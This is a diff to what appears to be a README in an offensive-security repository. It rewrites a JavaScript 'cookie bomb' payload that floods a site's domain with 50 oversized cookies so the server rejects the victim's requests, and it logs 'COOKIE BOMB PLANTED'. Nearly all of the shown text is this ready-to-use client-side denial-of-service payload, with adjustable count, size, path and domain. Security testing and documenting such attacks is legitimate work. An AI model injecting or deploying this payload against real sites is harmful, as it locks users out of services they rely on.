@@ -17,26 +17,30 @@ Typical use case scenarios:
 ## Code
 
 ```
-let cookCount = 3;     // adjust, if needed
-let cookLength = 3500; // adjust, if needed
-let cookPath = '/';    // adjust, if needed
-let cookDomain = window.document.domain; // adjust, if needed
-let cookExpire = 10;   // minutes; adjust, if needed
-let cookPostfix = '';
-if (location.protocol == 'https:') {
-  cookPostfix += ' Secure;';
+function cookieBomb() {
+  const cookieCount = 50;           // ADJUST, IF REQUIRED
+  const cookieLength = 4000;        // ADJUST, IF REQUIRED
+  const cookiePath = '/';           // ADJUST, IF REQUIRED
+  const cookieDomain = window.document.domain;   // ADJUST, IF REQUIRED
+  const cookieExpiryMinutes = 10;   // ADJUST, IF REQUIRED
+  const cookieName = 'cookie';      // ADJUST, IF REQUIRED
+  let cookiePostfix = '';           // ADJUST, IF REQUIRED
+  if (location.protocol == 'https:') {
+    cookiePostfix += ' Secure;';
+  }
+  function setCookie(inputCookieName, inputCookieValue, inputCookiePath, inputCookieDomain, inputCookieExpiryMinutes, inputCookiePostfix) {
+    const cookieExpiry = new Date(+ new Date() + inputCookieExpiryMinutes * 60 * 1000);
+    document.cookie = inputCookieName + '=' + inputCookieValue + '; path=' + inputCookiePath + '; domain=' + inputCookieDomain + '; expires=' + cookieExpiry.toUTCString() + ';' + inputCookiePostfix;
+  }
+  function setCookieBomb(inputCookieName, inputCookieCount, inputCookieLength, inputCookiePath, inputCookieDomain, inputCookieExpiryMinutes, inputCookiePostfix) {
+    const cookieValue = 'A'.repeat(inputCookieLength);
+    for(let index=0; index<inputCookieCount; index++) {
+      setCookie(inputCookieName + index, cookieValue, inputCookiePath, inputCookieDomain, inputCookieExpiryMinutes, inputCookiePostfix);
+    }
+  }
+  setCookieBomb(cookieName, cookieCount, cookieLength, cookiePath, cookieDomain, cookieExpiryMinutes, cookiePostfix);
+  displayLogMsg('COOKIE BOMB PLANTED');
 }
-function setCookie(inputKey, inputValue, inputPath, inputDomain, inputExpiry, inputPostfix) {
-  let cookExpiry = new Date(+ new Date() + inputExpiry * 60 * 1000);
-  document.cookie = inputKey + '=' + inputValue + '; path=' + inputPath + '; domain=' + inputDomain + '; expires=' + cookExpiry.toUTCString() + ';' + inputPostfix;
-}
-function setCookieBomb(inputCount, inputLength, inputPath, inputDomain, inputExpiry, inputPostfix) {
-  let cookValue = 'A'.repeat(inputLength);
-  for(let i=0; i<inputCount; i++) {
-    setCookie('cookie' + i, cookValue, inputPath, inputDomain, inputExpiry, inputPostfix);
-  }  
-}
-setCookieBomb(cookCount, cookLength, cookPath, cookDomain, cookExpire, cookPostfix);
 ```
 
 ## Test Environment
